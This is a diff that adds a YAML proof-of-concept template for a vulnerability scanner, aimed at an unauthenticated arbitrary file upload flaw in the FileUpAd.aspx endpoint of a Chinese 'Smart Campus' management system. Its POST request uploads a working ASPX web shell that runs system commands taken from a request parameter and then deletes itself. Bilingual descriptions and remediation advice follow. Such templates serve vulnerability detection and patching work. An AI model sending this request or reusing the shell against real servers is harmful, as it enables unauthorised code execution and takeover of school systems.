@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0220
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /Module/FileUpPage/FileUpAd.aspx?file_tmid=upload
+    Headers: 'Content-Type: multipart/form-data; boundary=----21909179191068471382830692394'
+    PostData: |-
+      ------21909179191068471382830692394
+      Content-Disposition: form-data; name="File"; filename="asd.aspx"
+      Content-Type: image/jpeg
+
+      <%@ Page Language="Jscript" validateRequest="false" %><%var c=new System.Diagnostics.ProcessStartInfo("cmd");var e=new System.Diagnostics.Process();var out:System.IO.StreamReader,EI:System.IO.StreamReader;c.UseShellExecute=false;c.RedirectStandardOutput=true;c.RedirectStandardError=true;e.StartInfo=c;c.Arguments="/c " + Request.Item["cmd"];e.Start();out=e.StandardOutput;EI=e.StandardError;e.Close();Response.Write(out.ReadToEnd() + EI.ReadToEnd());System.IO.File.Delete(Request.PhysicalPath);Response.End();%>
+      ------21909179191068471382830692394--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: asd.aspx
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 智慧校园(安校易)管理系统FileUpAd.aspx任意文件上传漏洞
+    Description: |-
+      智慧校园(安校易)管理系统  FileUpAd.aspx 接口处存在任意文件上传漏洞，未经身份验证的攻击者通过漏洞上传恶意后门文件，执行任意代码，从而获取到服务器权限。
+      上传请求里带的文件名是 `asd.aspx`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：title="智慧综合管理平台登入"
+  en:
+    Name: Smart Campus (AnXiaoYi) Management System FileUpAd.aspx Arbitrary File Upload Vulnerability
+    Description: |-
+      The FileUpAd.aspx endpoint of the Smart Campus (AnXiaoYi) Management System has an arbitrary file upload vulnerability; an unauthenticated attacker uploads a malicious backdoor file through the vulnerability and executes arbitrary code, thereby obtaining server privileges.
+      The upload request carries the file name `asd.aspx`, **and** the response returns a success status with the file name echoed in the response body → the server is judged to have accepted this upload (most upload endpoints return a file path/URL on success, which contains the file name).
+      This template only proves that "the file was accepted", which **does not mean it is executable** — proving getshell requires accessing the uploaded path afterwards (step two), but the corpus does not provide that path, so the second step was not generated; if the target echoes the request body verbatim (form echo page), false positives will occur — please review manually.
+    Solution: Upload endpoints must require authentication and perform dual validation of whitelisted extensions + Content-Type; rename uploaded files (do not keep user-supplied file names) and store them outside the web root; disable script parsing in upload directories (e.g., with Nginx `location ^~ /uploads { }` so requests are not forwarded to PHP).
+    AffectedProducts: 'Fingerprint: title="智慧综合管理平台登入"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
